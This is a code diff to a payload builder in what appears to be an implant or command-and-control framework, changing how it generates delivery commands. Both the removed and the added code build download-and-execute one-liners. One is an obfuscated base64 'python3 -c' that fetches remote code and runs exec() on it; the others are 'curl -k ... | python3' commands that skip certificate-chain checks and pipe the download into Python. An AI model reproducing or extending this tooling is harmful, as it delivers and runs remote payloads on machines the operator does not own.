@@ -20,7 +20,7 @@ from .config_runtime import RUNTIME_CONFIG_SOURCE
 from .implant_transports import get_transport_source
 from .onboarding_transports import get_onboarding_transport_source
 from .onetime_bootstrap import ONETIME_BOOTSTRAP_SOURCE
-from .tls_manager import cert_fingerprint
+from .tls_manager import cert_fingerprint, cert_public_key_pin
 
 PAYLOAD_TOKEN_RE = re.compile(r"^[A-Za-z0-9_-]{16,128}$")
 
@@ -115,17 +115,24 @@ class PayloadBuilder:
         return ""
 
     def _curl_command(self, url: str, ca_pem: str = "", expected_sha256: str = "") -> str:
-        if str(url or "").lower().startswith("https://") and ca_pem:
-            url_b64 = base64.b64encode(url.encode("utf-8")).decode("ascii")
-            ca_b64 = base64.b64encode(ca_pem.encode("utf-8")).decode("ascii")
-            code = (
-                "import base64,ssl,urllib.request as u;"
-                f"c=ssl.create_default_context(cadata=base64.b64decode('{ca_b64}').decode());"
-                f"d=u.urlopen(base64.b64decode('{url_b64}').decode(),context=c).read();"
-                "exec(d)"
-            )
-            return 'python3 -c "' + code + '"'
-        return f'curl -fsSL "{url}" | python3'
+        target = str(url or "")
+        if target.lower().startswith("https://"):
+            pin = ""
+            if ca_pem:
+                cert_path = self.runtime.settings.config_dir / "server.crt"
+                if cert_path.is_file():
+                    try:
+                        pin = cert_public_key_pin(cert_path)
+                    except Exception:
+                        pin = ""
+            if pin:
+                # Self-signed/local HTTPS: keep this delivery method as a real
+                # curl command. -k skips CA chain lookup while --pinnedpubkey
+                # still verifies the exact server public key.
+                return f'curl -k -fsSL --pinnedpubkey "sha256//{pin}" "{target}" | python3'
+            if ca_pem:
+                return f'curl -k -fsSL "{target}" | python3'
+        return f'curl -fsSL "{target}" | python3'
 
     def _base_methods(self, normal_launcher: str, download_url: str, launcher_hash: str = "", ca_pem: str = "") -> dict:
         ca = ca_pem or self._download_ca_pem(download_url)
